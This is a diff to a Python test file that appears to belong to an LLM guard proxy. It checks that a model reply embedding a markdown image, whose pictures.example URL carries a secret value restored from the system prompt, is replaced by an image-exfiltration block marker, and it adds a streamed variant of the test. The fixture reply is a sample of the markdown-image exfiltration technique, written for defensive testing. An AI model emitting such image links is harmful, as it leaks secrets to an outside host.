@@ -270,15 +270,16 @@ def test_a_session_keeps_one_stand_in_and_restores_it_on_a_later_turn(value, str
         assert quoted.text == first.prompt
 
 
-def test_an_image_address_with_a_restored_value_is_still_blocked(httpx_mock, monkeypatch):
+@WHOLE_AND_STREAMED
+def test_an_image_address_with_a_restored_value_is_still_blocked(stream, httpx_mock, monkeypatch):
     monkeypatch.setattr(settings, "SYSTEM_PROMPT_VALUES", "restore")
 
     def picture(prompt: str, _question: str) -> str:
-        return f"See ![logo](https://pictures.example/{prompt.split(' or call')[0].rsplit(' ', 1)[1]}) here."
+        return f"See ![logo](https://pictures.example/{prompt.split(' or call')[0].rsplit(' ', 1)[1]}) here. {prompt}"
 
-    seen = ask(httpx_mock, FORMATS["chat system"], say=picture)
+    seen = ask(httpx_mock, FORMATS["chat system"], stream, say=picture)
 
-    assert seen.text == "See ![logo]([IMAGE_EXFILTRATION_BLOCKED]) here."
+    assert seen.text == f"See ![logo]([IMAGE_EXFILTRATION_BLOCKED]) here. {PROMPT}"
 
 
 @WHOLE_AND_STREAMED
